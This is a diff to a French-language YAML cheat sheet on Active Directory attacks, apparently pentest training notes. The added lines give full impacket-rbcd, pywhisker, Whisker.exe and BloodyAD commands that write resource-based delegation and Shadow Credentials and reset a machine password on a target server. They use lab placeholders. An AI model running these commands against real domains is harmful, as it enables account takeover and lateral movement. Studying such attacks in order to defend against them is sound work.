@@ -33,6 +33,7 @@ sections:
       - "**Parade** : restreindre ces droits, `MachineAccountQuota` à 0, surveiller les deux attributs."
   - titre: Outils
     points:
-      - "`impacket-rbcd` — écriture du RBCD"
-      - "`pywhisker` — écriture de Shadow Credentials"
-      - "BloodHound pour repérer les droits"
+
+      - "RBCD (droit d'écriture sur `msDS-AllowedToActOnBehalfOfOtherIdentity`) : `impacket-rbcd -action write -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse`, puis `impacket-getST` comme dans la fiche RBCD ; BloodyAD `add rbcd SRV01 PC-MALVEILLANT$`."
+      - "Shadow Credentials (droit d'écriture sur `msDS-KeyCredentialLink`) : `pywhisker.py -d domaine.lab -u utilisateur -p motdepasse --target 'SRV01$' --action add --filename srv01`, ou `Whisker.exe add /target:SRV01$ /domain:domaine.lab /dc:dc01.domaine.lab /path:C:\\temp\\srv01.pfx /password:'MotDePasse1!'`."
+      - "BloodHound (SharpHound) repère les arêtes `GenericAll`, `WriteProperty`, `Owns` et `WriteDacl` vers l'objet machine ; `GenericAll` ouvre en plus `bloodyAD … add rbcd`, `add shadowCredentials`, `set password` sur le compte machine."
